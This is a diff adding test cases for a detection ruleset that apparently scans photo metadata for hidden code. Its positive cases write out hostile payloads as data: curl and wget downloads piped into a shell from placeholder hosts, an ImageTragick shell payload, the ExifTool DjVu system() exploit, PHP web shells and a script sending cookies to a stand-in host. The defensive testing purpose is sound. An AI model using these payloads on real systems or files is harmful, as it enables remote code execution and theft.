@@ -1,0 +1,126 @@
+# Test cases for rulesets/media/code.toml. Format: docs/FORMAT.md.
+# Text cases: `text` is searched in a region of kind `region` (default
+# "metadata"). Negative cases hold harmless text that looks similar: they keep
+# the expressions from raising false alarms on real photo metadata.
+ruleset = "filia-media"
+
+# --- FM-040 shell commands ---
+
+[[case]]
+rule = "FM-040"
+fires = true
+text = "$(curl -s http://example.invalid/x | sh)"
+note = "command substitution in an EXIF ImageDescription"
+
+[[case]]
+rule = "FM-040"
+fires = true
+region = "trailing"
+text = "wget http://example.invalid/a.sh | bash"
+note = "download piped into a shell, appended to a JPEG"
+
+[[case]]
+rule = "FM-040"
+fires = true
+text = "bash -c 'id > /tmp/x'"
+
+[[case]]
+rule = "FM-040"
+fires = true
+region = "content"
+text = "push graphic-context\nfill 'url(https://x\";/bin/sh -i\")'"
+note = "ImageTragick MVG content of a disguised file"
+
+[[case]]
+rule = "FM-040"
+fires = false
+text = "Sunset over the bay, $5 (souvenir) shop in the background"
+note = "a dollar sign followed by a parenthesis after a space"
+
+[[case]]
+rule = "FM-040"
+fires = false
+text = "fresh -cut flowers; curly hair | shiny"
+
+[[case]]
+rule = "FM-040"
+fires = false
+region = "name"
+text = "$(touch x).jpg"
+note = "file names are FM-050's job"
+
+# --- FM-041 Perl and system calls ---
+
+[[case]]
+rule = "FM-041"
+fires = true
+region = "content"
+text = "(metadata \"\\c${system('id')};\")"
+note = "the DjVu annotation of the ExifTool exploit"
+
+[[case]]
+rule = "FM-041"
+fires = true
+text = "<?php system($_GET['c']); ?>"
+
+[[case]]
+rule = "FM-041"
+fires = false
+text = "Canon EOS R5, exposure system (evaluative), exec. summary"
+
+# --- FM-042 PHP ---
+
+[[case]]
+rule = "FM-042"
+fires = true
+text = "<?php echo shell_exec($_GET['c']); ?>"
+note = "PHP in a JPEG comment"
+
+[[case]]
+rule = "FM-042"
+fires = true
+region = "trailing"
+text = "<?=`$_GET[0]`?>"
+
+[[case]]
+rule = "FM-042"
+fires = false
+text = "<?xpacket begin=\"\ufeff\" id=\"W5M0MpCehiHzreSzNTczkc9d\"?>"
+note = "every XMP packet starts like this"
+
+# --- FM-043 script and HTML event handlers ---
+
+[[case]]
+rule = "FM-043"
+fires = true
+text = "<script>fetch('//x.invalid/'+document.cookie)</script>"
+
+[[case]]
+rule = "FM-043"
+fires = true
+text = "<img src=x onerror=alert(1)>"
+
+[[case]]
+rule = "FM-043"
+fires = false
+text = "Description: the script supervisor on set; javascript tutorial cover"
+
+# --- FM-044 JSON in metadata ---
+
+[[case]]
+rule = "FM-044"
+fires = true
+text = "{\"mirror\":false,\"sensor_type\":\"rear\",\"Hdr\":\"normal\"}"
+note = "Xiaomi settings in a maker note: legitimate, but the pattern of the immich RCE"
+
+[[case]]
+rule = "FM-044"
+fires = false
+text = "Holiday {2026} at the lake"
+
+[[case]]
+rule = "FM-044"
+fires = false
+region = "trailing"
+text = "{\"a\": 1}"
+note = "the rule only looks at metadata"
